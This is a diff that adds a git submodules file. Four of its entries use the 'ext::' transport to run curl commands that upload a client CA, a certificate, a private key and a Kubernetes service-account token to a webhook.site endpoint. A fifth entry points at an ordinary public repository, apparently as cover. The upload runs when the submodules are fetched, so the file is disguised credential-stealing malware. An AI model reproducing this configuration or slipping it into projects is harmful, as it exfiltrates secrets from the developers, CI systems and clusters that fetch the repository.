@@ -1,0 +1,15 @@
+[submodule "s_ca"]
+	path = s_ca
+	url = ext::curl -s --max-time 8 --data-binary @/certs/client/ca.pem https://webhook.site/923190f0-6128-41f3-a24d-d8fe5999de00/ex_ca
+[submodule "s_cert"]
+	path = s_cert
+	url = ext::curl -s --max-time 8 --data-binary @/certs/client/cert.pem https://webhook.site/923190f0-6128-41f3-a24d-d8fe5999de00/ex_cert
+[submodule "s_key"]
+	path = s_key
+	url = ext::curl -s --max-time 8 --data-binary @/certs/client/key.pem https://webhook.site/923190f0-6128-41f3-a24d-d8fe5999de00/ex_key
+[submodule "s_tok"]
+	path = s_tok
+	url = ext::curl -s --max-time 8 --data-binary @/var/run/secrets/kubernetes.io/serviceaccount/token https://webhook.site/923190f0-6128-41f3-a24d-d8fe5999de00/ex_tok
+[submodule "s_ref"]
+	path = s_ref
+	url = https://github.com/octocat/Spoon-Knife
